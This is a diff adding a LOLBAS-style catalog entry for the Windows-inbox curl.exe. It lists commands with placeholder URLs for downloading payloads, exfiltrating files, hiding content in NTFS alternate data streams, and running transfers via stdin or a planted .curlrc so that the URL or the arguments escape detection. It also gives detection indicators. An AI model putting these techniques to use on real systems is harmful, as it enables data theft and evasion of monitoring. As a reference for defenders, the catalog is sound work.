@@ -1,0 +1,75 @@
+---
+Name: Curl.exe
+Description: Curl.exe is the Windows-inbox build of the cURL transfer client, shipped in System32 and SysWOW64 since Windows 10 1803. Besides downloading and uploading files it copies local files through file:// URLs, writes and reads NTFS alternate data streams, and auto-loads configuration files from user-writable locations, so it can transfer data with an empty command line.
+Author: Gabriel Haab
+Created: 2026-12-30
+Commands:
+  - Command: curl.exe -o {PATH_ABSOLUTE:.exe} {REMOTEURL}
+    Description: Downloads a file over any supported protocol to the given local path.
+    Usecase: Retrieve payloads or tooling with a Microsoft-signed OS binary.
+    Category: Download
+    Privileges: User
+    MitreID: T1105
+    OperatingSystem: Windows 10 1803, Windows 11
+    Tags:
+      - Download: HTTP
+  - Command: curl.exe -T {PATH_ABSOLUTE:.txt} {REMOTEURL}
+    Description: Uploads a local file to a remote server over any write-capable protocol.
+    Usecase: Exfiltrate a file over an allowed protocol through a signed OS binary.
+    Category: Upload
+    Privileges: User
+    MitreID: T1048.003
+    OperatingSystem: Windows 10 1803, Windows 11
+  - Command: curl.exe file:///{PATH_ABSOLUTE:.txt} -o {PATH_ABSOLUTE:.exe}
+    Description: Copies a local file through the file:// handler to a new path, without opening a network connection. Same use as `curl file:///path -o out` on Linux.
+    Usecase: Copy local files with a signed OS binary and no network telemetry.
+    Category: Copy
+    Privileges: User
+    MitreID: T1005
+    OperatingSystem: Windows 10 1803, Windows 11
+  - Command: curl.exe {REMOTEURL:.exe} -o {PATH_ABSOLUTE:.txt}:hidden
+    Description: Writes the transferred content into an NTFS alternate data stream of the target file, leaving the visible file unchanged.
+    Usecase: Stage downloaded content inside a hidden stream of a file that looks unchanged.
+    Category: ADS
+    Privileges: User
+    MitreID: T1564.004
+    OperatingSystem: Windows 10 1803, Windows 11
+  - Command: curl.exe file:///{PATH_ABSOLUTE:.txt}:hidden -o {PATH_ABSOLUTE:.exe}
+    Description: Copies content back out of an NTFS alternate data stream to a normal file. The stream is read through the same file:// handler, so no network connection is opened.
+    Usecase: Restore a file that was hidden in an alternate data stream, with a signed OS binary.
+    Category: ADS
+    Privileges: User
+    MitreID: T1564.004
+    OperatingSystem: Windows 10 1803, Windows 11
+  - Command: echo url = "{REMOTEURL}" | curl.exe -K -
+    Description: Reads the transfer options from stdin instead of the command line, so the destination never appears on the process command line.
+    Usecase: Download a file without the URL showing up in process-creation telemetry.
+    Category: Download
+    Privileges: User
+    MitreID: T1105
+    OperatingSystem: Windows 10 1803, Windows 11
+  - Command: |
+      Set-Content "$env:CURL_HOME\.curlrc" -Value 'url = "{REMOTEURL}"','silent','output = "{PATH_ABSOLUTE:.exe}"'
+      curl.exe
+    Description: Writes a config file and then runs curl.exe with no arguments. curl.exe reads `.curlrc` from the first location that exists among `%CURL_HOME%`, `%HOME%`, `%USERPROFILE%`, `%APPDATA%` and `%XDG_CONFIG_HOME%\curlrc`, and last from the directory curl.exe itself is in, so a portable copy dropped in a user-writable folder is enough. The file takes the same options as the command line.
+    Usecase: Perform a transfer with an empty command line, leaving no arguments for detection to match on.
+    Category: Download
+    Privileges: User
+    MitreID: T1105
+    OperatingSystem: Windows 10 1803, Windows 11
+Full_Path:
+  - Path: C:\Windows\System32\curl.exe
+  - Path: C:\Windows\SysWOW64\curl.exe
+Detection:
+  - IOC: curl.exe running with an empty or bare command line that still transfers data, meaning a default config was loaded.
+  - IOC: Creation or modification of .curlrc, _curlrc or curlrc under \Users\ (Sysmon EID 11).
+  - IOC: curl.exe command line containing -K - or --config -, or -K pointing into %TEMP%, %APPDATA% or a UNC share.
+  - IOC: curl.exe command line containing file:// URLs, which open no network connection.
+  - IOC: curl.exe connecting to a destination that is not on its command line, through an inherited http_proxy, https_proxy or all_proxy variable.
+  - IOC: In Windows PowerShell 5.1 a bare curl is the Invoke-WebRequest alias and produces no curl.exe process.
+Resources:
+  - Link: https://curl.se/docs/manpage.html
+  - Link: https://gtfobins.github.io/gtfobins/curl/
+  - Link: https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/curl
+Acknowledgement:
+  - Person: Gabriel Haab
